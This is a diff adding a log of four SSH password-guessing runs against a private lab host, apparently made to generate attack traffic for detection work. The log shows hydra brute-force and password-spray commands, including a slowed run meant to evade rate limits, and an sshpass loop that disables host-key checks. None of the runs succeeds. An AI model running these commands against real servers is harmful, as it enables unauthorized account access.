@@ -1,0 +1,59 @@
+### [1] ssh_bruteforce_1_thread (exit 124)
+$ hydra -l labuser -P /lab/passwords.txt -t 1 -I ssh://172.28.0.20
+Hydra v9.4 (c) 2022 by van Hauser/THC & David Maciejak - Please do not use in military or secret service organizations, or for illegal purposes (this is non-binding, these *** ignore laws and ethics anyway).
+
+Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2026-12-15 09:45:28
+[DATA] max 1 task per 1 server, overall 1 task, 40 login tries (l:1/p:40), ~40 tries per task
+[DATA] attacking ssh://172.28.0.20:22/
+[STATUS] 8.00 tries/min, 8 tries in 00:01h, 32 to do in 00:05h, 1 active
+[STATUS] 8.00 tries/min, 16 tries in 00:02h, 24 to do in 00:04h, 1 active
+[STATUS] 7.00 tries/min, 21 tries in 00:03h, 19 to do in 00:03h, 1 active
+[STATUS] 6.50 tries/min, 26 tries in 00:04h, 14 to do in 00:03h, 1 active
+The session file ./hydra.restore was written. Type "hydra -R" to resume session.
+
+### [2] ssh_password_spray (exit 0)
+$ printf 'admin\nroot\nlabuser\noracle\npostgres\ndeploy\nbackup\ntest\n' > /tmp/users.txt && head -3 /lab/passwords.txt > /tmp/spray.txt && hydra -L /tmp/users.txt -P /tmp/spray.txt -t 4 -I ssh://172.28.0.20
+Hydra v9.4 (c) 2022 by van Hauser/THC & David Maciejak - Please do not use in military or secret service organizations, or for illegal purposes (this is non-binding, these *** ignore laws and ethics anyway).
+
+Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2026-12-15 09:49:44
+[WARNING] Restorefile (ignored ...) from a previous session found, to prevent overwriting, ./hydra.restore
+[DATA] max 4 tasks per 1 server, overall 4 tasks, 24 login tries (l:8/p:3), ~6 tries per task
+[DATA] attacking ssh://172.28.0.20:22/
+1 of 1 target completed, 0 valid password found
+Hydra (https://github.com/vanhauser-thc/thc-hydra) finished at 2026-12-15 09:50:04
+
+### [3] ssh_guessing_openssh_client (exit 0)
+$ for p in $(head -20 /lab/passwords.txt); do sshpass -p "$p" ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o LogLevel=ERROR labuser@172.28.0.20 true; done; true
+Permission denied, please try again.
+Permission denied, please try again.
+Permission denied, please try again.
+Permission denied, please try again.
+Permission denied, please try again.
+Permission denied, please try again.
+Permission denied, please try again.
+Permission denied, please try again.
+Permission denied, please try again.
+Permission denied, please try again.
+Permission denied, please try again.
+Permission denied, please try again.
+Permission denied, please try again.
+Permission denied, please try again.
+Permission denied, please try again.
+Permission denied, please try again.
+Permission denied, please try again.
+Permission denied, please try again.
+Permission denied, please try again.
+Permission denied, please try again.
+
+### [4] ssh_bruteforce_slow (exit 0)
+$ head -15 /lab/passwords.txt > /tmp/slow.txt && hydra -l labuser -P /tmp/slow.txt -c 7 -I ssh://172.28.0.20
+Hydra v9.4 (c) 2022 by van Hauser/THC & David Maciejak - Please do not use in military or secret service organizations, or for illegal purposes (this is non-binding, these *** ignore laws and ethics anyway).
+
+[INFO] setting max tasks per host to 1 due to -c option usage
+Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2026-12-15 09:51:42
+[DATA] max 1 task per 1 server, overall 1 task, 15 login tries (l:1/p:15), ~15 tries per task
+[DATA] attacking ssh://172.28.0.20:22/
+[STATUS] 6.00 tries/min, 6 tries in 00:01h, 9 to do in 00:02h, 1 active
+[STATUS] 5.50 tries/min, 11 tries in 00:02h, 4 to do in 00:01h, 1 active
+1 of 1 target completed, 0 valid password found
+Hydra (https://github.com/vanhauser-thc/thc-hydra) finished at 2026-12-15 09:54:34
